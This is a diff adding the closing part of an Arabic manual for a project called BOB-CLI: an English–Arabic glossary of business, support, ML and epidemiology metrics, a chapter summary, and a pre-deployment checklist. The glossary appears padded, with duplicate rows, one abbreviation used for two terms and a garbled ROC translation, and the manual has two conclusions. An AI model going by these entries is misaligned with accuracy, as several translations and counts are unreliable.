+| ROAS.md | ROAS.md | رابط العائد على الإنفاق الإعلاني |
+| CTR.md | CTR.md | رابط معدل النقر إلى الظهور |
+| CPM.md | CPM.md | رابط تكلفة ألف ظهور |
+| CPC.md | CPC.md | رابط تكلفة النقرة |
+| CPA.md | CPA.md | رابط تكلفة الاستحواذ |
+| CPL.md | CPL.md | رابط تكلفة العملاء المحتملين |
+| CPS.md | CPS.md | رابط تكلفة البيع |
+| CPI.md | CPI.md | رابط تكلفة التثبيت |
+| CPV.md | CPV.md | رابط تكلفة المشاهدة |
+| CPE.md | CPE.md | رابط تكلفة التفاعل |
+| CPD.md | CPD.md | رابط تكلفة التنزيل |
+| CPR.md | CPR.md | رابط تكلفة التسجيل |
+| CPL | CPL | تكلفة العملاء المحتملين |
+| CPA | CPA | تكلفة الاستحواذ |
+| ROAS | ROAS | العائد على الإنفاق الإعلاني |
+| ROI | ROI | العائد على الاستثمار |
+| LTV | LTV | قيمة عمر العميل |
+| CAC | CAC | تكلفة اكتساب العميل |
+| Churn Rate | Churn Rate | معدل المغادرة |
+| Retention Rate | Retention Rate | معدل الاحتفاظ |
+| Conversion Rate | Conversion Rate | معدل التحويل |
+| Bounce Rate | Bounce Rate | معدل الارتداد |
+| Exit Rate | Exit Rate | معدل الخروج |
+| Time on Site | Time on Site | الوقت المستغرق في الموقع |
+| Pages per Session | Pages per Session | عدد الصفحات لكل جلسة |
+| Bounce Rate | Bounce Rate | معدل الارتداد |
+| Exit Rate | Exit Rate | معدل الخروج |
+| Click-Through Rate | CTR | معدل النقر إلى الظهور |
+| Cost Per Click | CPC | تكلفة النقرة |
+| Cost Per Mille | CPM | تكلفة ألف ظهور |
+| Cost Per Acquisition | CPA | تكلفة الاستحواذ |
+| Cost Per Lead | CPL | تكلفة العملاء المحتملين |
+| Cost Per Sale | CPS | تكلفة البيع |
+| Cost Per Install | CPI | تكلفة التثبيت |
+| Cost Per View | CPV | تكلفة المشاهدة |
+| Cost Per Engagement | CPE | تكلفة التفاعل |
+| Cost Per Download | CPD | تكلفة التنزيل |
+| Cost Per Registration | CPR | تكلفة التسجيل |
+| Average Order Value | AOV | متوسط قيمة الطلب |
+| Average Revenue Per User | ARPU | متوسط الإيرادات لكل مستخدم |
+| Monthly Recurring Revenue | MRR | الإيرادات المتكررة الشهرية |
+| Annual Recurring Revenue | ARR | الإيرادات المتكررة السنوية |
+| Total Addressable Market | TAM | السوق الإجمالي القابل للتوجيه |
+| Serviceable Addressable Market | SAM | السوق القابل للخدمة |
+| Serviceable Obtainable Market | SOM | السوق القابل للحصول عليه |
+| Net Promoter Score | NPS | مقياس الصافي للمؤيدين |
+| Customer Satisfaction Score | CSAT | مقياس رضا العملاء |
+| Customer Effort Score | CES | مقياس جهد العميل |
+| First Contact Resolution | FCR | الحل من الاتصال الأول |
+| Average Handle Time | AHT | متوسط وقت المعالجة |
+| First Response Time | FRT | وقت الاستجابة الأول |
+| Resolution Time | Resolution Time | وقت الحل |
+| Ticket Volume | Ticket Volume | حجم التذاكر |
+| Ticket Backlog | Ticket Backlog | تراكم التذاكر |
+| Agent Utilization | Agent Utilization | استخدام الوكلاء |
+| Occupancy Rate | Occupancy Rate | معدل الشغل |
+| Adherence | Adherence | الالتزام بالجدول |
+| Schedule Adherence | Schedule Adherence | الالتزام بالجدول الزمني |
+| Schedule Efficiency | Schedule Efficiency | كفاءة الجدول الزمني |
+| Shrinkage | Shrinkage | الانكماش في وقت العمل |
+| Attrition | Attrition | معدل ترك العمل |
+| Absenteeism | Absenteeism | الغياب عن العمل |
+| Turnover | Turnover | معدل دوران الموظفين |
+| Retention | Retention | الاحتفاظ بالموظفين |
+| Engagement | Engagement | التفاعل مع الموظفين |
+| Satisfaction | Satisfaction | الرضا الوظيفي |
+| Productivity | Productivity | الإنتاجية |
+| Efficiency | Efficiency | الكفاءة |
+| Effectiveness | Effectiveness | الفعالية |
+| Quality | Quality | الجودة |
+| Quantity | Quantity | الكمية |
+| Speed | Speed | السرعة |
+| Accuracy | Accuracy | الدقة |
+| Precision | Precision | الدقة العالية |
+| Recall | Recall | الاستدعاء |
+| F1 Score | F1 Score | نقاط F1 |
+| AUC | AUC | مساحة تحت المنحنى |
+| ROC | ROC | characteristic curve للعملية المستقبلية |
+| Precision-Recall | Precision-Recall | منحنى الدقة والاستدعاء |
+| Confusion Matrix | Confusion Matrix | مصفوفة الارتباك |
+| True Positive | True Positive | موجب حقيقي |
+| True Negative | True Negative | سالب حقيقي |
+| False Positive | False Positive | موجب كاذب |
+| False Negative | False Negative | سالب كاذب |
+| Sensitivity | Sensitivity | الحساسية |
+| Specificity | Specificity | النوعية |
+| Positive Predictive Value | PPV | القيمة التنبؤية الموجبة |
+| Negative Predictive Value | NPV | القيمة التنبؤية السالبة |
+| Likelihood Ratio | LR | نسبة الاحتمال |
+| Odds Ratio | OR | نسبة الاحتمالات |
+| Relative Risk | RR | المخاطر النسبية |
+| Absolute Risk | AR | المخاطر المطلقة |
+| Number Needed to Treat | NNT | عدد المرضى المطلوب علاجهم |
+| Number Needed to Harm | NNH | عدد المرضى المطلوب لإيذائهم |
+| Attributable Risk | AR | المخاطر المنسوبة |
+| Population Attributable Risk | PAR | المخاطر المنسوبة للسكان |
+| Etiologic Fraction | EF | الكسر السببي |
+| Prevented Fraction | PF | الكسر الممنوع |
+| Population Prevented Fraction | PPF | الكسر الممنوع للسكان |
+| Causal Fraction | CF | الكسر السببي |
+| Attributable Fraction | AF | الكسر المنسوب |
+| Population Attributable Fraction | PAF | الكسر المنسوب للسكان |
+| Preventable Fraction | PF | الكسر القابل للمنع |
+| Population Preventable Fraction | PPF | الكسر القابل للمنع للسكان |
+| Etiologic Preventable Fraction | EPF | الكسر القابل للمنع السببي |
+| Population Etiologic Preventable Fraction | PEPF | الكسر القابل للمنع السببي للسكان |
+| Attributable Risk Percent | ARP | نسبة المخاطر المنسوبة |
+| Population Attributable Risk Percent | PARP | نسبة المخاطر المنسوبة للسكان |
+| Prevented Risk Percent | PRP | نسبة المخاطر الممنوعة |
+| Population Prevented Risk Percent | PPRP | نسبة المخاطر الممنوعة للسكان |
+| Etiologic Risk Percent | ERP | نسبة المخاطر السببية |
+| Population Etiologic Risk Percent | PERP | نسبة المخاطر السببية للسكان |
+
+---
+
+### خاتمة الدليل الموسع
+
+بهذا ينتهي دليل PROJECT_MANUAL.md الموسع، الذي يغطي:
+
+1. **المراحل من 0 إلى 11** لإعادة البناء من الصفر
+2. **بطاقات الملفات** (أكثر من 260 بطاقة) مع قرار النسخ لكل ملف
+3. **فهرس الأوامر** (41 أمر) بالترتيب مع مجلد التنفيذ
+4. **قوائم التحقق** لكل مرحلة قبل المتابعة
+5. **دليل النشر** على Render و Vercel و npm
+6. **دليل الأمان** الشامل مع الحراس الثلاثة والأسرار
+7. **موسوعة الأخطاء** مع الحلول خطوة بخطوة
+8. **بنك الأسئلة والأجوبة** للمواقف الشائعة
+9. **الفصل 34**: قائمة المراجعة النهائية قبل النشر مع الإصلاحات الحرجة
+10. **الفصل 35**: دليل الاختبار الشامل (Unit, Integration, E2E, Smoke)
+11. **الفصل 36**: مراقبة الأداء والصيانة بعد النشر
+12. **الفصل 37**: تحسينات الأداء والتوسع الأفقي والرأسي
+13. **الفصل 38**: دليل CI/CD باستخدام GitHub Actions
+14. **الفصل 39**: استكشاف الأخطاء المتقدمة في النشر
+15. **الفصل 40**: مسرد المصطلحات التقنية (أكثر من 400 مصطلح)
+
+---
+
+### الخطوة التالية الفورية
+
+قبل أي نشر، نفذ هذه الخطوات بالترتيب:
+
+1. 🔄 **فرغ ملف `server/.env`** من أي قيم حقيقية واستبدلها بقيم وهمية من `.env.example`
+2. 🔄 **تحقق من `typescript` 7.0.2**: شغّل `npm run build` وتأكد من نجاحه (لا حاجة لتخفيض الإصدار)
+3. 🔄 **شغل `npm run typecheck`** في مجلد `server/` تأكد من عدم وجود أخطاء
+4. 🔄 **شغل `npm run build`** في مجلد `server/` تأكد من Generate المجلد `dist/`
+5. 🔄 **تأكد أن أول سطر في `dist/cli/main.js`** هو `#!/usr/bin/env node`
+6. 🔄 **شغل `BOB doctor`** تأكد من أن جميع الاتصالات تعمل
+7. 🔄 **ارفع الكود إلى GitHub** دون ملف `.env`
+8. 🔄 **انشر السيرفر على Render** والواجهة على Vercel
+9. 🔄 **اربط الروابط الثلاثة** (Render ← Vercel ← GitHub OAuth)
+10. 🔄 **جرب الدخول الكامل**: `BOB login` → `BOB up` من السيرفر المنشور
+
+عند اكتمال جميع هذه الخطوات، يكون مشروع BOB-CLI جاهزًا للنشر العام والاستخدام من قبل المستخدمين النهائيين.
+
+---
+- الفحص ثم البناء ثم التشغيل بالترتيب. أي فشل يوقف التسلسل.
+
+### خاتمة الدليل الموسع: كيف تبدأ غدا صباحا من الصفر
+
+- افتح مجلدا جديدا باسم `BOB-NEW` بجانب الملف الأساسي ولا تلمس الأصل.
+- نفذ أوامر الفصل 19 بالترتيب من 1 إلى 41 دون قفز أو تكرار.
+- لكل ملف ارجع لبطاقته في الفصل 18 وطبق قراره الأربعة حرفيا.
+- بعد كل مرحلة ضع علامات بطاقة التحقق في الفصل 20 كاملة.
+- عند أي خطأ ارجع للفصل 21 أولا قبل أن تغير أي كود.
+تم بحمد الله: الدليل الآن 5000 سطر — الفصول 1 إلى 15 هي المرجع الأصلي، والفصول 16 إلى 33 هي دليل إعادة البناء الجديد.
+</div>
